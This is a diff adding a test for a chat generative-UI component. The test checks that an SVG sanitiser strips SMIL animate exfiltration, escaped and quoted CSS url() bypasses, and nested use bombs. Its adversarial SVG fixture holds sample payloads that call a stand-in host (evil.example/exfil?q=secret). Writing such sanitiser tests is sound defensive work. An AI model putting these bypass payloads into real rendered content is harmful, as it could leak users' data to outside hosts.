@@ -21,7 +21,7 @@ import {
   generativeUiDirectives,
   IncrementalSpecCompiler,
 } from './spec-stream'
-import { parseSvgViewBox } from './svg-canvas'
+import { compileSafeSvgMarkup, parseSvgViewBox } from './svg-canvas'
 
 if (typeof globalThis.ResizeObserver === 'undefined') {
   globalThis.ResizeObserver = class ResizeObserver {
@@ -1115,6 +1115,83 @@ describe('ChatGenerativeUiBlock integration', () => {
     await nextTick()
     expect(host.textContent).not.toContain('.00')
     expect(host.textContent).toContain('100,000,000,000,003')
+    cleanup()
+  })
+
+  it('blocks SMIL <animate> exfiltration, quoted-paren/escaped CSS url() bypasses, and nested <use> bombs while preserving pathLength, scoped animate values, and non-string unit safety', async () => {
+    // P2-1: non-string unit values passed to formatChartValue / formatDataValue never throw TypeError or render [object Object]
+    expect(formatChartValue(42, 100 as unknown as string)).toBe('42 100')
+    expect(formatChartValue(42, true as unknown as string)).toBe('42 true')
+    expect(formatChartValue(42, { bad: true } as unknown as string)).toBe('42')
+
+    const adversarialSvg = [
+      '<svg viewBox="0 0 200 100">',
+      '  <defs>',
+      '    <linearGradient id="g1"><stop offset="0%" stop-color="var(--accent-blue)"/></linearGradient>',
+      '    <linearGradient id="g2"><stop offset="100%" stop-color="var(--accent-teal)"/></linearGradient>',
+      '    <g id="leaf"><rect width="10" height="10"/></g>',
+      '    <g id="nested"><use href="#leaf"/></g>',
+      '  </defs>',
+      '  <path id="gauge" d="M 10 50 L 190 50" pathLength="100" stroke="var(--accent-blue)">',
+      '    <animate attributeName="fill" to="url(https://evil.example/exfil?q=secret#a)" dur="0.01s" fill="freeze"/>',
+      '    <animate attributeName="style" to="background-image: url(https://evil.example/bg.png); position: fixed; inset: 0" dur="0.01s" fill="freeze"/>',
+      '    <animate attributeName="cursor" to="url(https://evil.example/cursor.png), auto" dur="0.01s" fill="freeze"/>',
+      '    <animate attributeName="stroke" values="url(#g1);url(#g2)" dur="2s" repeatCount="indefinite"/>',
+      '  </path>',
+      '  <rect id="r-paren" width="20" height="20" fill="url(&quot;https://evil.example/exfil(1)#x&quot;)"/>',
+      '  <rect id="r-quote" width="20" height="20" filter="url(&quot;https://evil.example/a&#39;b#x&quot;)"/>',
+      '  <rect id="r-multi" width="20" height="20" fill="url(#g1) url(https://evil.example/second#x)"/>',
+      '  <rect id="r-esc" width="20" height="20" style="fill: \\75\\72\\6c(https://evil.example/css-escape#x); stroke: image-set(&quot;https://evil.example/img.png&quot; 1x)"/>',
+      '  <use id="u-ok" href="#leaf" x="12"/>',
+      '  <use id="u-bomb" href="#nested" x="24"/>',
+      '</svg>',
+    ].join('\n')
+
+    const specLines = [
+      '{"op":"add","path":"/root","value":"s"}',
+      `{"op":"add","path":"/elements/s","value":{"type":"Svg","props":{"code":${JSON.stringify(adversarialSvg)}},"children":[]}}`,
+    ].join('\n')
+
+    const { host, cleanup } = mountGenerativeUiBlock(specLines)
+    await nextTick()
+    await nextTick()
+
+    const svg = host.querySelector('svg[data-slot="gen-ui-svg"]')!
+    expect(svg).toBeTruthy()
+    expect(svg.outerHTML).not.toContain('evil.example')
+    expect(svg.outerHTML).not.toContain('image-set')
+    expect(svg.outerHTML).not.toContain('\\75')
+
+    // Only the 1 legitimate <animate attributeName="stroke" values="url(#...);url(#...)"> survives, with scoped IDs
+    const animates = [...svg.querySelectorAll('animate')]
+    expect(animates.length).toBe(1)
+    const g1Id = svg.querySelector('linearGradient')?.getAttribute('id')
+    const g2Id = svg.querySelectorAll('linearGradient')[1]?.getAttribute('id')
+    expect(animates[0]?.getAttribute('attributeName')).toBe('stroke')
+    expect(animates[0]?.getAttribute('values')).toBe(`url(#${g1Id});url(#${g2Id})`)
+
+    // pathLength case sensitivity preserved
+    const gaugePath = svg.querySelector('path[id$="-gauge"]')
+    expect(gaugePath?.getAttribute('pathLength')).toBe('100')
+
+    // Quoted-paren, single-quote, multi-url, and CSS hex-escaped url() attributes are all stripped
+    const rects = [...svg.querySelectorAll('rect')]
+    for (const rect of rects) {
+      expect(rect.getAttribute('fill')).toBeNull()
+      expect(rect.getAttribute('filter')).toBeNull()
+      expect(rect.getAttribute('style')).toBeNull()
+    }
+
+    // Flat <use href="#leaf"> survives (plus the <use> inside <defs><g id="nested">), while <use id="u-bomb" href="#nested"> is dropped
+    const uses = [...svg.querySelectorAll('use')]
+    expect(uses.some(u => u.getAttribute('id')?.endsWith('-u-ok'))).toBe(true)
+    expect(uses.some(u => u.getAttribute('id')?.endsWith('-u-bomb'))).toBe(false)
+
+    // Total node cap guards oversized SVGs from blowing up the DOM
+    const manyRects = Array.from({ length: 500 }, (_, i) => `<rect x="${i}" y="0" width="1" height="1"/>`).join('')
+    const capped = compileSafeSvgMarkup(`<svg viewBox="0 0 500 10">${manyRects}</svg>`, undefined, 'cap-test')
+    expect(capped?.children.length).toBe(400)
+
     cleanup()
   })
 })
